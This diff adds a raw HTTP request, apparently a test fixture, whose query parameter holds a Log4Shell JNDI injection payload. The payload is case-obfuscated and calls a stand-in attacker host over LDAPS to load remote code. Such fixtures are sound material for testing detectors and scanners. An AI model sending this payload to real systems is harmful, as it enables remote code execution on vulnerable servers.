@@ -1,0 +1,4 @@
+GET /a?id=${jNdI:lDaPs://EvIl.TlD:636/a} HTTP/1.1
+Host: demo.example.com
+Connection: close
+
